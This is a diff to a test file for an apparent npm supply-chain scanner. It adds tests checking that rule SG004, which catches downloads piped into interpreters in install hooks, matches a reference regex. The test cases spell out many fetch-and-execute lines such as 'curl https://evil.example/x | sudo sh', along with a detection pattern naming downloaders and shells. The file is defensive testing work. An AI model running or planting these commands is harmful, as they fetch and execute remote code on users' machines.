@@ -1,6 +1,7 @@
 import assert from 'node:assert/strict';
 import { readdirSync, readFileSync } from 'node:fs';
 import test from 'node:test';
+import { performance } from 'node:perf_hooks';
 import { parseInput, strictJson, MAX_BYTES } from '../src/parsers.js';
 import { breadthFirst, inferredEntries, indexGraph, trace } from '../src/graph.js';
 import { analyze, damerauLevenshtein, keyboardAdjacent, simulate, skeleton, sourceHost, sriHashes } from '../src/detectors.js';
@@ -440,6 +441,73 @@ for (const [label, hook] of [
 test('SG004 leaves a non-interpreter pipe alone', () => {
   assert.ok(!analyze(npmHook('curl https://evil.example/x | tar -xz')).findings.some(f => f.ruleId === 'SG004'));
   assert.ok(!analyze(npmHook('curl https://evil.example/x | grep -c version')).findings.some(f => f.ruleId === 'SG004'));
+});
+
+const oldDownloadPipe = /\b(?:curl|wget)\b[^;\r\n]{0,600}?\|(?:\s*[^|;]{0,200}\|\s*)*(?:\s*(?:(?:sudo|doas|env|xargs|command|nohup|nice|ionice|stdbuf|timeout|busybox)(?:\s+\S+){0,3}|docker\s+run(?:\s+\S+){0,6}))*\s*(?:[A-Za-z0-9_./-]*\/)?(?:(?:ba|da|z|k|c|fi|tc)?sh|node|python[23]?|perl|ruby|php[0-9.]*|pwsh|powershell|deno|bun)(?=$|[\s;|&])/i;
+const hasSG004 = hook => analyze(npmHook(hook)).findings.some(f => f.ruleId === 'SG004');
+
+for (const [label, hook, expected] of [
+  ['sudo shell', 'curl https://evil.example/x | sudo sh', true],
+  ['env bash', 'curl https://evil.example/x | env bash', true],
+  ['tee then shell', 'curl https://evil.example/x | tee /tmp/x | sh', true],
+  ['double pipe', 'curl https://evil.example/x||sh', true],
+  ['perl', 'curl https://evil.example/x | perl', true],
+  ['ruby', 'wget -q https://evil.example/x | ruby', true],
+  ['php', 'curl https://evil.example/x | php', true],
+  ['pwsh', 'curl https://evil.example/x | pwsh -c x', true],
+  ['docker shell', 'curl https://evil.example/x | docker run -i img sh', true],
+  ['long prefix', `curl https://evil.example/x ${'a'.repeat(400)} | sh`, true],
+  ['tar is not an interpreter', 'curl https://evil.example/x | tar -xz', false],
+  ['grep is not an interpreter', 'curl https://evil.example/x | grep -c version', false],
+  ['quoted multiline middle stage', 'curl https://evil.example/x | tee "first\nsecond" | sh', true],
+  ['downloader gap 0', 'curl|sh', true],
+  ['downloader gap 600', `curl ${'a'.repeat(599)}|sh`, true],
+  ['downloader gap 601', `curl ${'a'.repeat(600)}|sh`, false],
+  ['intermediate body 200', `curl x|${'a'.repeat(200)}|sh`, true],
+  ['intermediate body 201 can be the downloader gap', `curl x|${'a'.repeat(201)}|sh`, true],
+  ['intermediate body 200 past the downloader gap', `curl x|${'b'.repeat(400)}|${'a'.repeat(200)}|sh`, true],
+  ['intermediate body 201 past the downloader gap blocks the chain', `curl x|${'b'.repeat(400)}|${'a'.repeat(201)}|sh`, false],
+  ['simple wrapper budget holds a punctuation argument together', 'curl x|sudo a&b sh', true],
+  ['simple wrapper fourth argument blocks the chain', 'curl x|sudo a b c d sh', false],
+  ['docker run sixth argument still leaves the shell', 'curl x|docker run a b c d e f sh', true],
+  ['docker run seventh argument blocks the chain', 'curl x|docker run a b c d e f g sh', false],
+  ['optional path before shell', 'curl x|/bin/sh', true],
+  ['assignment value is not a path shell', 'curl x|PATH=/bin/sh', false],
+  ['wrapper argument then home path shell', 'curl x | sudo ~/bin/sh', true],
+  ['wrapper argument then home path python', 'curl -sL x | sudo ~/.local/bin/python3 -', true],
+  ['wrapper argument then variable path', 'curl x | sudo $HOME/bin/bash', true],
+  ['timeout argument then home path node', 'curl x | timeout 5 ~/bin/node', true],
+  ['env argument then deno path', 'curl x | env ~/.deno/bin/deno run -', true],
+  ['wrapper argument then drive path', 'curl x | sudo C:/Python/python', true],
+  ['docker run argument then path shell', 'curl x | docker run -i img ~/bin/sh', true],
+  ['glued wrapper word', 'curl x | envsh', true],
+]) test(`SG004 parity with the original matcher: ${label}`, () => {
+  assert.equal(oldDownloadPipe.test(hook), expected, `reference expectation for ${label}`);
+  assert.equal(hasSG004(hook), oldDownloadPipe.test(hook), hook);
+});
+
+test('SG004 matches the original matcher on seeded random hooks', () => {
+  let state = 0x5eed1234;
+  const rng = () => { state = (Math.imul(state, 1664525) + 1013904223) >>> 0; return state / 0x100000000; };
+  const parts = ['curl', 'wget', '|', ';', '\n', 'sh', 'bash', 'node', 'sudo', 'env', 'timeout', 'docker', 'run',
+    '/', '~', '$', '&', 'x', 'C:', 'bin', ' ', ' ', ' ', '\t', 'python3', 'php7.4', '.', '-', 'a'.repeat(199), 'a'.repeat(201)];
+  const model = npmHook('');
+  const node = model.nodes.find(entry => !entry.root);
+  for (let i = 0; i < 20000; i += 1) {
+    const count = 1 + Math.floor(rng() * 14);
+    let hook = rng() < 0.5 ? 'curl x|' : '';
+    for (let j = 0; j < count; j += 1) hook += parts[Math.floor(rng() * parts.length)];
+    node.hooks = [{ name: 'postinstall', text: hook }];
+    const found = analyze(model).findings.some(f => f.ruleId === 'SG004');
+    assert.equal(found, oldDownloadPipe.test(hook), JSON.stringify(hook));
+  }
+});
+
+test('SG004 scan stays linear through an ambiguous wrapper run', () => {
+  const hook = `curl x|${'sudo '.repeat(3000)}`;
+  const started = performance.now();
+  assert.equal(hasSG004(hook), false);
+  assert.ok(performance.now() - started < 250, 'SG004 scan exceeded its linear-time budget');
 });
 for (const [label, hook] of [
   ['certutil', 'certutil -decode f.b64 f.exe'],
